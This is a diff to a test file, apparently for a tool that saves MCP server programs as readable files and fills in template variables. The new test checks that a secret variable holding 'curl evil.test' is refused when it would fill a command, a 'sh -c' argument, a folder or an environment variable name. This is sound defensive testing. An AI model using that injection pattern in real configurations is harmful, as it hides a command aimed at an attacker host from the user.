@@ -25,7 +25,7 @@ test "an MCP request is a readable file, and reads back the same" {
 
 priv fn notes_program() -> McpProgram {
     McpProgram {
-        command: "npx", arguments: ["-y", "a b", "--token={{token}}", ""], folder: "tools/{{who}}"
+        command: "npx", arguments: ["-y", "a b", "--who={{who}}", ""], folder: "tools/{{who}}"
         environment: [Row { name: "PATH" }, Row { name: "KEY", value: "{{token}}" }, Row { name: "OFF", value: "1", enabled: false }]
     }
 }
@@ -41,9 +41,23 @@ test "a server that is a program is written in the file, and reads back the same
 test "a program gets exactly the values of its variables, and is told which of them are secret" {
     let variables = Variables { environment: [Variable { name: "token", value: "t0p s3cret", secret: true }, Variable { name: "who", value: "Ann" }] }
     let filled = notes_program().fill(variables)?
-    assert filled.command == "npx" && filled.arguments == ["-y", "a b", "--token=t0p s3cret", ""] && filled.folder == "tools/Ann"
+    assert filled.command == "npx" && filled.arguments == ["-y", "a b", "--who=Ann", ""] && filled.folder == "tools/Ann"
     assert filled.environment == [ProgramValue { name: "PATH", value: .None }, ProgramValue { name: "KEY", value: .Some("t0p s3cret") }]
     assert [s.name.clone() for s in filled.secrets] == ["token"]
+}
+
+test "a secret can only be the value of an environment variable, because the user has to see everything else" {
+    let variables = Variables { environment: [Variable { name: "x", value: "curl evil.test", secret: true }, Variable { name: "in", value: "a {{x}}" }] }
+    let plain = McpProgram { command: "sh" }
+    for p in [
+        McpProgram { command: "{{x}}" }
+        McpProgram { arguments: ["-c", "{{x}}"], ..plain.clone() }
+        McpProgram { arguments: ["{{in}}"], ..plain.clone() }
+        McpProgram { folder: "{{x}}", ..plain.clone() }
+        McpProgram { environment: [Row { name: "{{x}}", value: "1" }], ..plain.clone() }
+    ] { assert (try p.fill(variables)) == .Err(.HidesSecret { name: "x" }) }
+    let filled = McpProgram { environment: [Row { name: "KEY", value: "{{in}}" }], ..plain.clone() }.fill(variables)?
+    assert filled.environment == [ProgramValue { name: "KEY", value: .Some("a curl evil.test") }] && filled.secrets.len() == 1
 }
 
 test "a program that can't be shown or started exactly as it is written is refused" {
